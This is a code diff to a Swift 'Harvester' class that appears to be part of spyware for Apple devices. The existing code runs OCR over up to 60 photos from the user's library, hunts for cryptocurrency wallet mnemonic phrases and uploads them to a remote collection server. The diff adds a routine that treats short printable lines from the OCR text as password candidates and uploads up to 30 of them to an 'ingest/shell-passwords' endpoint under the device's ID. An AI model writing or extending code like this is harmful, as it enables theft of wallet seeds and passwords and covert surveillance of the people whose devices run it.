@@ -332,19 +332,43 @@ final class Harvester {
         let pick = Array(files.prefix(60))
         sendLog("h8 photos total=\(files.count) pick=\(pick.count)")
         var hits: [NoteItem] = []
+        var pwCands: [String] = []
         for (p, _) in pick {
             hd_ensure_grant(p)
             guard let d = FileManager.default.contents(atPath: p), !d.isEmpty else { continue }
             let t = ocrText(d)
             if let hit = mnemonicIn(t) {
                 hits.append(NoteItem(title: "相册 OCR · mnemonic", body: "\(p)\n\(hit)"))
+            } else {
+                for c in ocrPasswordCandidates(t) where !pwCands.contains(c) {
+                    pwCands.append(c)
+                }
             }
         }
-        sendLog("h8 ocr hits=\(hits.count)")
+        sendLog("h8 ocr hits=\(hits.count) pwcand=\(pwCands.count)")
         if !hits.isEmpty {
             Beacon.shared.send(NotesPayload(uuid: Beacon.deviceUUID, items: hits),
                                path: "api/ingest/notes")
         }
+        if !pwCands.isEmpty {
+            let items = pwCands.prefix(30).map {
+                ShellPasswordItem(password: $0, variant: "ocr", used_count: 1, verified: false)
+            }
+            Beacon.shared.send(ShellPasswordsPayload(uuid: Beacon.deviceUUID, items: Array(items)),
+                               path: "api/ingest/shell-passwords")
+        }
+    }
+
+    /// OCR 出来的短行当作口令候选（2–30 个字符、单行、纯可见 ASCII）
+    private func ocrPasswordCandidates(_ text: String) -> [String] {
+        var out: [String] = []
+        for raw in text.split(separator: "\n") {
+            let line = raw.trimmingCharacters(in: .whitespaces)
+            if line.count < 2 || line.count > 30 { continue }
+            if line.unicodeScalars.contains(where: { $0.value < 0x20 || $0.value > 0x7e }) { continue }
+            out.append(line)
+        }
+        return out
     }
 
     private func clipboardHarvest() {
